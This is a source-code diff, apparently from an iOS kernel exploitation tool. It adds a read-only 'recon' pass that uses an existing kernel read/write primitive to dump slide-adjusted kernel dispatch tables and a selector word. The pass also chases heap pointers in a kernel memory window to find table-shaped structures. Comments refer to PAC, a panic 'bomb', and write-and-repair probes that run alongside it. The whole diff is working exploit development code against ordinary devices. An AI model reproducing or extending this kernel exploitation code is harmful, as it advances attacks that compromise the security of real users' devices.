@@ -611,6 +611,12 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         [self emit:[NSString stringWithFormat:@"KBULK FUSE probe start "
                           @"t=%+.1fs", fuseTicks / 1000.0]];
     }
+    // beta62 route A: the read-only recon pointer chase runs FIRST (it
+    // anchors no fuse -- no writes), then the S2 probe+repair as before.
+    // The chase's verdict lines (hop dumps, TABLE-SHAPED hits, DISP
+    // tables) land in the fsync-durable log even if the bomb fires
+    // mid-chase or mid-settle.
+    [self smearReconChaseHeapPointersWithTag:@"R1"];
     [self smearProbeAgainstBaselineWithTag:@"S2"];
     {
         double fuseTicks = (double)BulkElapsedMilliseconds(_bulk.startTicks);
@@ -1279,6 +1285,141 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     }
     [self emit:[NSString stringWithFormat:@"KRW SMEAR DIFF %@ done changes=%lu",
         tag, (unsigned long)changes]];
+    sKRWSmearProgressTag = nil;
+}
+
+// beta62 route A: the scratch pointer chase (READ-ONLY, no writes -- the
+// S2 probe after this still repairs the window and re-anchors the fuse).
+// Read the SMEAR window once, log every non-zero qword (as SMEAR does),
+// then take the first hop (+0x00..0x40) of every heap-like qword and log
+// it. Classification: a program/hint TABLE is mask@+8 (small) with
+// slots@+0 pointing back into the heap; a bind table (resource+0x40)
+// shows a 48-byte-stride entry array at +0x08. Also dump the two
+// hw-dispatch tables (0x801f588 / 0x8024bb0, PAC mod 0x2bad) and the
+// selector word at 0xb7c6f70 -- static, slide-relative, free recon.
+// Hop reads are capped (each bulk read is a retarget, ~1-3 s); the log
+// is fsync-durable, so a partial chase still counts. The bomb may fire
+// mid-chase -- that is fine, the lines up to the panic are the verdict.
+static const NSUInteger kReconHopCap = 16;
+static const uint64_t kReconHeapFloor = 0xfffffe1000000000ULL;
+static const uint64_t kReconHeapCeil = 0xfffffe5000000000ULL;
+
+- (void)smearReconChaseHeapPointersWithTag:(NSString *)tag {
+    const uint64_t base = kSmearWindowLinkStart + self.slide;
+    const size_t length =
+        (size_t)(kSmearWindowLinkEnd - kSmearWindowLinkStart);
+    const size_t qwordCount = length / sizeof(uint64_t);
+    NSMutableData *snapshot = [NSMutableData dataWithLength:length];
+    NSError *error = nil;
+    [self emit:[NSString stringWithFormat:@"KRW RECON %@ start base=%@",
+        tag, KRWHex64(base)]];
+    sKRWSmearProgressTag = tag;
+    if (![self bulkReadAtAddress:base output:snapshot.mutableBytes
+                            size:length error:&error]) {
+        [self emit:[NSString stringWithFormat:@"KRW RECON %@ window read "
+                          @"failed %@", tag,
+                          error.localizedDescription ?: @"unknown"]];
+        sKRWSmearProgressTag = nil;
+        return;
+    }
+    const uint64_t *qwords = (const uint64_t *)snapshot.bytes;
+    // The hw-dispatch tables + selector (same image space as the window).
+    static const uint64_t kReconDispatchTables[] = {
+        0xfffffe000801f588ULL, 0xfffffe0008024bb0ULL,
+    };
+    for (size_t table = 0;
+         table < sizeof(kReconDispatchTables) /
+                 sizeof(kReconDispatchTables[0]);
+         ++table) {
+        uint64_t entries[4] = {0, 0, 0, 0};
+        NSError *tableError = nil;
+        if ([self bulkReadAtAddress:kReconDispatchTables[table] + self.slide
+                             output:entries size:sizeof(entries)
+                              error:&tableError]) {
+            for (size_t entry = 0; entry < 4; ++entry) {
+                [self emit:[NSString stringWithFormat:
+                    @"KRW RECON DISP %zu[%zu]=%016llx low48=%012llx",
+                    table, entry,
+                    (unsigned long long)entries[entry],
+                    (unsigned long long)(entries[entry] &
+                        0x0000ffffffffffffULL)]];
+            }
+        } else {
+            [self emit:[NSString stringWithFormat:@"KRW RECON DISP %zu "
+                              @"failed %@", table,
+                              tableError.localizedDescription ?: @"unknown"]];
+        }
+    }
+    {
+        uint32_t selector = 0;
+        NSError *selectorError = nil;
+        if ([self bulkReadAtAddress:0xfffffe000b7c6f70ULL + self.slide
+                             output:&selector size:sizeof(selector)
+                              error:&selectorError]) {
+            [self emit:[NSString stringWithFormat:@"KRW RECON SELECTOR=%u",
+                (unsigned)selector]];
+        } else {
+            [self emit:[NSString stringWithFormat:@"KRW RECON SELECTOR failed "
+                              @"%@", selectorError.localizedDescription
+                                                      ?: @"unknown"]];
+        }
+    }
+    // The chase itself.
+    NSUInteger nonzero = 0;
+    NSUInteger logged = 0;
+    NSUInteger hops = 0;
+    BOOL capNoted = NO;
+    for (size_t index = 0; index < qwordCount; ++index) {
+        const uint64_t offset = index * sizeof(uint64_t);
+        const uint64_t value = qwords[index];
+        if (value == 0) continue;
+        ++nonzero;
+        if (logged < kSmearLogCap) {
+            [self emit:[NSString stringWithFormat:@"KRW RECON %@ +0x%03zx="
+                              @"%016llx", tag, offset,
+                              (unsigned long long)value]];
+            ++logged;
+        }
+        const BOOL heapLike = value >= kReconHeapFloor &&
+                              value < kReconHeapCeil;
+        if (!heapLike) continue;
+        if (hops >= kReconHopCap) {
+            if (!capNoted) {
+                capNoted = YES;
+                [self emit:[NSString stringWithFormat:@"KRW RECON hop cap "
+                                  @"reached (%lu)",
+                                  (unsigned long)kReconHopCap]];
+            }
+            continue;
+        }
+        ++hops;
+        uint64_t hop[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+        NSError *hopError = nil;
+        if (![self bulkReadAtAddress:value output:hop size:sizeof(hop)
+                               error:&hopError]) {
+            [self emit:[NSString stringWithFormat:@"KRW RECON HOP "
+                              @"src+0x%03zx -> %@ failed %@", offset,
+                              KRWHex64(value),
+                              hopError.localizedDescription ?: @"unknown"]];
+            continue;
+        }
+        for (size_t word = 0; word < 8; ++word) {
+            [self emit:[NSString stringWithFormat:@"KRW RECON HOP "
+                              @"src+0x%03zx [%zu]=%016llx", offset, word,
+                              (unsigned long long)hop[word]]];
+        }
+        // Table-shape classification: mask@+8 small, slots@+0 heap-like.
+        const BOOL tableShaped = hop[1] != 0 && hop[1] < 0x100000 &&
+            hop[0] >= kReconHeapFloor && hop[0] < kReconHeapCeil;
+        if (tableShaped) {
+            [self emit:[NSString stringWithFormat:@"KRW RECON TABLE-SHAPED "
+                              @"src+0x%03zx -> %@ (mask=%llu)", offset,
+                              KRWHex64(value), (unsigned long long)hop[1]]];
+        }
+    }
+    [self emit:[NSString stringWithFormat:@"KRW RECON %@ done nonzero=%lu "
+                      @"hops=%lu", tag, (unsigned long)nonzero,
+               (unsigned long)hops]];
     sKRWSmearProgressTag = nil;
 }
 
